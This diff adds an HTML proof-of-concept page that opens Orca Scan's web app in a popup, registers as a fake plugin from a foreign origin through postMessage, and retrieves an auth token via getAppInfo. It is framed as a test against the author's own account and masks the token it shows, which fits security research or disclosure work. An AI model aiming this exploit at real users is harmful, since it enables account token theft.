@@ -1,0 +1,40 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Orca Scan postMessage PoC (own account only)</title>
+<h1>Orca Scan plugin-bridge PoC — own test account only</h1>
+<p>1. Log in to cloud.orcascan.com in this browser as the test account.
+2. Click the button. It opens the app as a popup, registers as a fake plugin
+from this foreign origin, and calls getAppInfo.
+3. Token is shown masked only (length + first/last 4). Never paste it anywhere.</p>
+<button id="go">Open Orca app and call getAppInfo</button>
+<pre id="log"></pre>
+<script>
+const log = m => document.getElementById('log').textContent += m + "\n";
+let popup = null, registered = false, calls = 0;
+window.addEventListener('message', e => {
+  if (e.origin !== 'https://cloud.orcascan.com') return;
+  const d = e.data || {};
+  const token = d.payload && d.payload.token;
+  const safe = JSON.parse(JSON.stringify(d));
+  if (safe.payload && safe.payload.token)
+    safe.payload.token = 'len=' + token.length + ' ' + token.slice(0,4) + '…' + token.slice(-4);
+  log('message origin=' + e.origin + ' data=' + JSON.stringify(safe).slice(0, 400));
+  if (d._registered) { registered = true; log('REGISTERED as fake plugin'); call(); }
+  if (token) log('TOKEN RECEIVED len=' + token.length + ' masked=' + token.slice(0,4) + '…' + token.slice(-4));
+});
+function call() {
+  if (calls++ > 5) return;
+  popup.postMessage({_call: 'getAppInfo', args: [], originId: 'poc-foreign-origin', _requestId: 'req_' + calls}, '*');
+  log('sent _call getAppInfo #' + calls);
+  setTimeout(call, 3000);
+}
+document.getElementById('go').onclick = () => {
+  popup = window.open('https://cloud.orcascan.com/', 'orca-poc');
+  log('popup opened; retrying _register until _registered…');
+  const iv = setInterval(() => {
+    if (registered) { clearInterval(iv); return; }
+    popup.postMessage({_register: true, originId: 'poc-foreign-origin'}, '*');
+    log('sent _register');
+  }, 2000);
+};
+</script>
